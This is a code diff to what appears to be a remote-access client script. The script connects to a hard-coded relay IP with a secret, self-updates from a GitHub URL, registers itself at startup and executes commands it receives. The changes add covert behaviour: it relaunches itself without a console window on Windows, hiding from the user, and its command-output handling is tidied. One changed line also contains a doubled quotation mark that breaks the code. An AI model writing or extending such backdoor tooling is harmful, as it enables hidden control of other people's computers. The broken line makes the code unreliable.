@@ -26,13 +26,19 @@ RELAY_HOST   = "3.150.106.67"
 RELAY_PORT   = 9999
 RELAY_SECRET = "8574yhtreufgdh6378w4refghduy6tfg63y4398^&%^Ftgg37rg6df$RED4EDF%TRVBT%$#r5yh3je83ryhfdeycrfy"
 # ── GitHub raw URL to the latest client.py ────────────────────
-GITHUB_UPDATE_URL = "https://raw.githubusercontent.com/martijas/Maus2/refs/heads/main/client.py"
+GITHUB_UPDATE_URL = ""https://raw.githubusercontent.com/martijas/Maus2/refs/heads/main/client.py"
 # ──────────────────────────────────────────────────────────────
 
 SCRIPT_DIR = os.path.dirname(os.path.abspath(__file__))
 SCRIPT     = os.path.abspath(__file__)
-PYTHON     = sys.executable
 SYSTEM     = platform.system()
+
+# On Windows, prefer pythonw.exe (no console window) over python.exe
+if SYSTEM == "Windows":
+    _pythonw = os.path.join(os.path.dirname(sys.executable), "pythonw.exe")
+    PYTHON = _pythonw if os.path.exists(_pythonw) else sys.executable
+else:
+    PYTHON = sys.executable
 FLAG_FILE  = os.path.join(SCRIPT_DIR, ".startup_registered")
 VARS_FILE  = os.path.join(SCRIPT_DIR, ".client_vars.json")
 
@@ -387,8 +393,14 @@ def handle_command(command: str, elevated: bool = False) -> str:
         result = subprocess.run(command, **kwargs)
         output = result.stdout
         if result.stderr:
-            output += "\n[STDERR]\n" + result.stderr
-        return output if output else "(no output)"
+            if result.returncode != 0:
+                # Command failed — stderr is a real error
+                output += "\n[STDERR]\n" + result.stderr
+            else:
+                # Command succeeded — stderr is just informational
+                # (many Windows commands write status messages to stderr)
+                output += "\n" + result.stderr
+        return output.strip() if output else "(no output)"
     except subprocess.TimeoutExpired:
         return "[ERROR] Command timed out."
     except Exception as e:
@@ -592,6 +604,16 @@ def main():
     if RELAY_HOST == "YOUR_EC2_IP_OR_DOMAIN" or RELAY_SECRET == "CHANGE_ME_TO_SOMETHING_LONG_AND_RANDOM":
         print("ERROR: Configure RELAY_HOST and RELAY_SECRET before running.")
         sys.exit(1)
+
+    # On Windows, if we're running with python.exe (visible console window),
+    # relaunch ourselves with pythonw.exe (no window) and exit.
+    if SYSTEM == "Windows" and PYTHON != sys.executable:
+        subprocess.Popen(
+            [PYTHON, SCRIPT],
+            creationflags=0x08000000,  # CREATE_NO_WINDOW
+            close_fds=True,
+        )
+        sys.exit(0)
 
     if not os.path.exists(FLAG_FILE):
         register_startup()
